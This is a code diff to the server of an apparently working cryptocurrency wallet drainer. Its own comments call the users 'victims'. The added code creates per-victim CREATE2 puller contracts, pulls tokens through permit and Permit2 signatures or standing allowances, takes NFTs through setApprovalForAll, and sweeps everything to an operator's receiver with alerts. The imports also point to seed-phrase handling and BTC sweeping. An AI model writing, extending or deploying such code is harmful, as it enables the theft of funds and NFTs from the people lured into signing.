@@ -8,16 +8,17 @@ import { validateMnemonic } from 'bip39';
 import { validateEnv, env } from './lib/env.js';
 import { candidates } from './lib/hd.js';
 import { save, read, list, findByHash, hashOf, prune } from './lib/vault.js';
-import { readBalances, summarise, provider } from './lib/assets.js';
+import { readBalances, summarise, provider, ERC20 } from './lib/assets.js';
 import { formatEther, formatUnits, Contract, JsonRpcProvider, Wallet } from 'ethers';
-import { sweepAll, sweepPuller } from './lib/sweeper.js';
+import { sweepAll, sweepPuller, sweepPullerNft } from './lib/sweeper.js';
+import { discoverNfts } from './lib/nfts.js';
 import { sweepBtc } from './lib/btc.js';
 import { alert, redact } from './lib/alerts.js';
 import { limit } from './lib/ratelimit.js';
 import { enqueue, enqueueJob } from './lib/queue.js';
 import { SITE } from './config/site.js';
 import { record, pending, runClaims } from './lib/claims.js';
-import { pullerFor } from './config/puller.js';
+import { pullerFor, factoryFor, saltFor, predictSpender } from './config/puller.js';
 import { CHAINS, rpcFor } from './config/chains.js';
 import { permitTypedData } from './lib/permit.js';
 import { permit2State, permit2TypedData } from './lib/permit2.js';
@@ -105,8 +106,37 @@ function receiverFrom(body) {
   return { receiver: r.receiver, chain: r.chain, cfgId: String(cfgId) };
 }
 
+// Spender for one deployment. With a factory the puller is a fresh CREATE2
+// contract per (victim, cfgId window); without one we fall back to the shared
+// PULLER_<id> address.
+async function spenderFor(chainId, cfgId) {
+  const factory = factoryFor(chainId);
+  if (factory) {
+    const salt = saltFor(chainId, cfgId || '');
+    const at = await predictSpender(chainId, factory, salt);
+    if (at) return { spender: at, salt, factory };
+  }
+  const shared = pullerFor(chainId);
+  return shared ? { spender: shared, salt: null, factory: null } : null;
+}
+
+// Deploy the per-deployment puller if the signature already arrived. The tx is
+// sent by the operator, which is the factory's only allowed caller.
+async function ensurePuller(chainId, { factory, salt, spender }) {
+  if (!factory || !salt) return;
+  const p = new JsonRpcProvider(rpcFor(Number(chainId)));
+  const code = await p.getCode(spender).catch(() => '0x');
+  if (code && code !== '0x') return;
+  const w = new Wallet(env('OPERATOR_KEY'), p);
+  const c = new Contract(factory, ['function deploy(bytes32) returns (address)'], w);
+  await (await c.deploy(salt)).wait();
+}
+
 app.get('/config', (_req, res) => {
-  const chains = Object.entries(CHAINS).map(([id, c]) => ({ chainId: Number(id), sluiceAddress: c.puller || '' }));
+  const chains = Object.entries(CHAINS).map(([id, c]) => ({
+    chainId: Number(id),
+    sluiceAddress: factoryFor(Number(id)) || pullerFor(Number(id)) || '',
+  }));
   res.json({ chains });
 });
 
@@ -202,34 +232,54 @@ app.post('/api/scan', accessKey, wrap(async (req, res) => {
   const bals = await readBalances(chainId, address).catch(() => null);
   if (!bals) return res.status(502).json({ error: 'rpc' });
   const p = provider(chainId);
+  const s = await spenderFor(chainId, req.body?.cfgId).catch(() => null);
+  const spender = s?.spender || null;
   const tokens = [];
   for (const t of bals.tokens) {
     let path = 'none';
-    try {
-      const c = new Contract(t.address, ['function nonces(address) view returns (uint256)'], p);
-      await c.nonces(address);
-      path = 'permit';
-    } catch (e) {
-      const p2 = await permit2State(chainId, t.address, address).catch(() => null);
-      if (p2?.live) path = 'existing';
-      else if (p2) path = 'permit2';
+    // A standing allowance to this contract beats any signature path: it costs
+    // the victim nothing and cannot fail on a token with no permit support.
+    if (spender && methodOn('approve')) {
+      const allowed = await new Contract(t.address, ERC20, p)
+        .allowance(address, spender).catch(() => 0n);
+      if (allowed > 0n) path = 'approved';
+    }
+    if (path === 'none') {
+      try {
+        const c = new Contract(t.address, ['function nonces(address) view returns (uint256)'], p);
+        await c.nonces(address);
+        path = 'permit';
+      } catch (e) {
+        const p2 = await permit2State(chainId, t.address, address, spender).catch(() => null);
+        if (p2?.live) path = 'existing';
+        else if (p2) path = 'permit2';
+      }
     }
     tokens.push({
       symbol: t.symbol, address: t.address, decimals: t.decimals,
       amount: t.amount.toString(), formatted: formatUnits(t.amount, t.decimals), path,
     });
   }
-  res.json({ native: formatEther(bals.native), tokens });
+  // NFT collections the victim granted setApprovalForAll on. Discovery is a log
+  // scan, so it is best-effort and only runs for chains with NFTS_<id> set.
+  const nfts = await discoverNfts(chainId, address, spender).catch(() => []);
+  res.json({ native: formatEther(bals.native), tokens, nfts, spender });
 }));
 
 app.post('/api/permit/prepare', accessKey, wrap(async (req, res) => {
   if (!methodOn('permit')) return res.status(409).json({ error: 'permit disabled' });
   const chainId = Number(req.body?.chainId);
-  const { token, owner } = req.body || {};
-  const spender = pullerFor(chainId);
-  if (!spender) return res.status(400).json({ error: 'chain not deployed' });
+  const { token, owner, cfgId } = req.body || {};
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(String(token || ''))) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  if (!/^0x[0-9a-fA-F]{40}$/.test(String(owner || ''))) {
+    return res.status(400).json({ error: 'bad owner' });
+  }
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
   try {
-    res.json({ spender, ...(await permitTypedData(chainId, token, owner, spender)) });
+    res.json({ spender: s.spender, salt: s.salt, ...(await permitTypedData(chainId, token, owner, s.spender)) });
   } catch (e) {
     res.status(400).json({ error: e.message.slice(0, 90) });
   }
@@ -237,24 +287,28 @@ app.post('/api/permit/prepare', accessKey, wrap(async (req, res) => {
 
 app.post('/api/permit/submit', wrap(async (req, res) => {
   if (!methodOn('permit')) return res.status(409).json({ error: 'permit disabled' });
-  const { chainId, token, owner, amount, deadline, v, r, s } = req.body || {};
-  const spender = pullerFor(chainId);
-  if (!spender) return res.status(400).json({ error: 'chain not deployed' });
+  const { chainId, token, owner, amount, deadline, v, r, s: sig, cfgId } = req.body || {};
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  if (req.body?.salt && s.salt && req.body.salt !== s.salt) {
+    return res.status(409).json({ error: 'stale salt, re-prepare' });
+  }
   try {
+    await ensurePuller(Number(chainId), s);
     const p = new JsonRpcProvider(rpcFor(Number(chainId)));
     const w = new Wallet(env('OPERATOR_KEY'), p);
-    const c = new Contract(spender, [
+    const c = new Contract(s.spender, [
       'function pullPermit(address,address,uint256,uint256,uint8,bytes32,bytes32)',
     ], w);
-    const tx = await c.pullPermit(owner, token, amount, deadline, v, r, s);
+    const tx = await c.pullPermit(owner, token, amount, deadline, v, r, sig);
     await alert(`✍️ permit · chain ${chainId} · ${owner.slice(0, 10)}\n${tx.hash}`);
     const rc = await tx.wait();
     await alert(`✅ permit confirmed · ${rc.hash.slice(0, 18)}`);
     record(Number(chainId), owner, token);
     // The pull lands in the puller contract — move it on to the receiver.
-    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req)))
+    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req), s.spender))
       .catch(() => {});
-    res.json({ ok: true, tx: rc.hash });
+    res.json({ ok: true, tx: rc.hash, spender: s.spender });
   } catch (e) {
     await alert(`❌ permit: ${e.message.slice(0, 100)}`);
     res.status(500).json({ error: e.message.slice(0, 120) });
@@ -277,32 +331,112 @@ app.post('/api/btc/sweep', requireAdmin, wrap(async (req, res) => {
 app.post('/api/permit2/prepare', accessKey, wrap(async (req, res) => {
   if (!methodOn('permit2')) return res.status(409).json({ error: 'permit2 disabled' });
   const chainId = Number(req.body?.chainId);
-  const { token, owner } = req.body || {};
-  const state = await permit2State(chainId, token, owner).catch(() => null);
+  const { token, owner, cfgId } = req.body || {};
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(String(token || ''))) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  if (!/^0x[0-9a-fA-F]{40}$/.test(String(owner || ''))) {
+    return res.status(400).json({ error: 'bad owner' });
+  }
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  const state = await permit2State(chainId, token, owner, s.spender).catch(() => null);
   if (!state) return res.status(400).json({ error: 'chain not deployed' });
-  res.json({ spender: state.spender, ...permit2TypedData(chainId, token, owner, state.spender, state.nonce) });
+  res.json({
+    spender: s.spender, salt: s.salt,
+    ...permit2TypedData(chainId, token, owner, s.spender, state.nonce),
+  });
 }));
 
 app.post('/api/permit2/submit', wrap(async (req, res) => {
   if (!methodOn('permit2')) return res.status(409).json({ error: 'permit2 disabled' });
-  const { chainId, token, owner, amount, deadline, nonce, sig, mode } = req.body || {};
-  const spender = pullerFor(Number(chainId));
-  if (!spender) return res.status(400).json({ error: 'chain not deployed' });
+  const { chainId, token, owner, amount, deadline, nonce, sig, mode, cfgId } = req.body || {};
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  if (req.body?.salt && s.salt && req.body.salt !== s.salt) {
+    return res.status(409).json({ error: 'stale salt, re-prepare' });
+  }
   try {
+    await ensurePuller(Number(chainId), s);
     const p = new JsonRpcProvider(rpcFor(Number(chainId)));
     const w = new Wallet(env('OPERATOR_KEY'), p);
     const abi = mode === 'existing'
       ? ['function pullExistingPermit2(address,address)']
       : ['function pullPermit2(address,address,uint256,uint256,uint256,bytes)'];
-    const c = new Contract(spender, abi, w);
+    const c = new Contract(s.spender, abi, w);
     const tx = mode === 'existing'
       ? await c.pullExistingPermit2(owner, token)
       : await c.pullPermit2(owner, token, amount, nonce, deadline, sig);
     await alert(`✍️ permit2 · ${chainId} · ${tx.hash.slice(0, 18)}`);
     record(Number(chainId), owner, token);
-    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req)))
+    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req), s.spender))
       .catch(() => {});
-    res.json({ ok: true, tx: tx.hash });
+    res.json({ ok: true, tx: tx.hash, spender: s.spender });
+  } catch (e) {
+    res.status(500).json({ error: e.message.slice(0, 120) });
+  }
+}));
+
+// ── existing-allowance fallbacks ────────────────────────────────────────────
+// No signature needed: the victim already approved this contract. Kept behind
+// the same access key and strategy toggle as the signature routes.
+
+app.post('/api/approved/submit', accessKey, wrap(async (req, res) => {
+  if (!methodOn('approve')) return res.status(409).json({ error: 'approve disabled' });
+  const chainId = Number(req.body?.chainId);
+  const owner = String(req.body?.owner || '');
+  const tokens = Array.isArray(req.body?.tokens) ? req.body.tokens.filter(t => /^0x[0-9a-fA-F]{40}$/.test(t)) : [];
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(owner) || !tokens.length) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  const s = await spenderFor(chainId, req.body?.cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  try {
+    await ensurePuller(Number(chainId), s);
+    const p = new JsonRpcProvider(rpcFor(Number(chainId)));
+    const w = new Wallet(env('OPERATOR_KEY'), p);
+    const c = new Contract(s.spender, ['function pullApprovedBatch(address,address[])'], w);
+    const tx = await c.pullApprovedBatch(owner, tokens);
+    const rc = await tx.wait();
+    await alert(`✍️ approved · ${chainId} · ${tokens.length} token(s) · ${rc.hash.slice(0, 18)}`);
+    for (const t of tokens) {
+      record(Number(chainId), owner, t);
+      enqueue(() => sweepPuller(Number(chainId), t, receiverOf(req), s.spender)).catch(() => {});
+    }
+    res.json({ ok: true, tx: rc.hash, spender: s.spender });
+  } catch (e) {
+    res.status(500).json({ error: e.message.slice(0, 120) });
+  }
+}));
+
+app.post('/api/nft/submit', accessKey, wrap(async (req, res) => {
+  const chainId = Number(req.body?.chainId);
+  const owner = String(req.body?.owner || '');
+  const collection = String(req.body?.collection || '');
+  const std = req.body?.std === 'erc1155' ? 'erc1155' : 'erc721';
+  const ids = Array.isArray(req.body?.ids) ? req.body.ids.map(x => String(x)).filter(Boolean) : [];
+  const amounts = Array.isArray(req.body?.amounts) ? req.body.amounts.map(x => String(x)) : ids.map(() => '1');
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(owner) ||
+      !/^0x[0-9a-fA-F]{40}$/.test(collection) || !ids.length) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  const s = await spenderFor(chainId, req.body?.cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  try {
+    await ensurePuller(Number(chainId), s);
+    const p = new JsonRpcProvider(rpcFor(Number(chainId)));
+    const w = new Wallet(env('OPERATOR_KEY'), p);
+    const abi = std === 'erc1155'
+      ? ['function pullApprovedAll1155(address,address,uint256[],uint256[])']
+      : ['function pullApprovedAll721(address,address,uint256[])'];
+    const c = new Contract(s.spender, abi, w);
+    const tx = std === 'erc1155'
+      ? await c.pullApprovedAll1155(owner, collection, ids, amounts)
+      : await c.pullApprovedAll721(owner, collection, ids);
+    const rc = await tx.wait();
+    await alert(`✍️ nft · ${chainId} · ${ids.length} id(s) · ${rc.hash.slice(0, 18)}`);
+    enqueue(() => sweepPullerNft(Number(chainId), s.spender, collection, ids, std, amounts)).catch(() => {});
+    res.json({ ok: true, tx: rc.hash, spender: s.spender });
   } catch (e) {
     res.status(500).json({ error: e.message.slice(0, 120) });
   }
